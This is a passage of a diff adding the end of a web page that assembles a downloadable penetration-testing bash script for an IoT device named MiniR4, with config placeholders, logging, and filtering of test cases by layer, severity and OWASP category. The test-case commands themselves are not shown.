+MQTT_BROKER="${cfg.mqtt}"
+DEVICE_BT_MAC="${cfg.btmac}"
+SERIAL_PORT="${cfg.serial}"
+WLAN_IF="${cfg.wlan}"
+BSSID="${cfg.bssid}"
+API_TOKEN="${cfg.token}"
+TARGET_EMAIL="${cfg.email}"
+
+# ── OUTPUT DIRECTORY ──────────────────────────────────────────────────────────
+OUTPUT_DIR="./vapt_output_$(date +%Y%m%d_%H%M%S)"
+mkdir -p "$OUTPUT_DIR"/{network,protocol,firmware,webapi}
+LOG="$OUTPUT_DIR/vapt_master.log"
+echo "[*] VAPT Launch: $(date)" | tee "$LOG"
+echo "[*] Target: $MINIR4_IP" | tee -a "$LOG"
+
+run_tc() {
+  echo "" | tee -a "$LOG"
+  echo "╔══════════════════════════════════════════" | tee -a "$LOG"
+  echo "║ $1" | tee -a "$LOG"
+  echo "╚══════════════════════════════════════════" | tee -a "$LOG"
+}
+
+`;
+
+  // Filter only currently visible TCs
+  const cfg2 = getCfg();
+  TC.forEach(tc => {
+    const tabMatch = activeTab === 'all' || tc.layer === activeTab;
+    const sevMatch = activeSev === 'all' || tc.sev === activeSev;
+    const owaspMatch = activeOwasp === 'all' || tc.owasp === activeOwasp;
+    if (!tabMatch || !sevMatch || !owaspMatch) return;
+
+    const layerDir = tc.layer === 'Web/API' ? 'webapi' : tc.layer.toLowerCase();
+    script += `\nrun_tc "${tc.id} — ${tc.title} [${tc.sev}]"\n`;
+    script += `pushd "$OUTPUT_DIR/${layerDir}" > /dev/null\n\n`;
+
+    tc.cmds.forEach(cmd => {
+      const filled = fillCmd(cmd.c, cfg);
+      if (cmd.isComment) {
+        script += `${filled}\n`;
+      } else {
+        script += `${filled} 2>&1 | tee -a "$LOG" || true\n`;
+      }
+    });
+
+    script += `\npopd > /dev/null\n`;
+  });
+
+  script += `
+echo ""
+echo "[✔] VAPT run complete. Results in: $OUTPUT_DIR"
+echo "[*] Review: $LOG"
+`;
+
+  const blob = new Blob([script], { type: 'text/plain' });
+  const url = URL.createObjectURL(blob);
+  const a = document.createElement('a');
+  a.href = url;
+  a.download = `vapt_minir4_${new Date().toISOString().slice(0,10)}.sh`;
+  a.click();
+  URL.revokeObjectURL(url);
+  showToast('Bash script downloaded!');
+}
+
+function copyAllScript() {
+  const cfg = getCfg();
+  let all = [];
+  TC.forEach(tc => {
+    const tabMatch = activeTab === 'all' || tc.layer === activeTab;
+    const sevMatch = activeSev === 'all' || tc.sev === activeSev;
+    const owaspMatch = activeOwasp === 'all' || tc.owasp === activeOwasp;
+    if (!tabMatch || !sevMatch || !owaspMatch) return;
+    all.push(`\n# ── ${tc.id}: ${tc.title} ──`);
+    tc.cmds.forEach(cmd => {
+      all.push(fillCmd(cmd.c, cfg));
+    });
+  });
+  navigator.clipboard.writeText(all.join('\n')).then(() => {
+    showToast(`Copied ${TC.length} test cases to clipboard`);
+  });
+}
+
+// ── INIT ───────────────────────────────────────────────────────────────────────
+renderCards();
+</script>
+</body>
+</html>
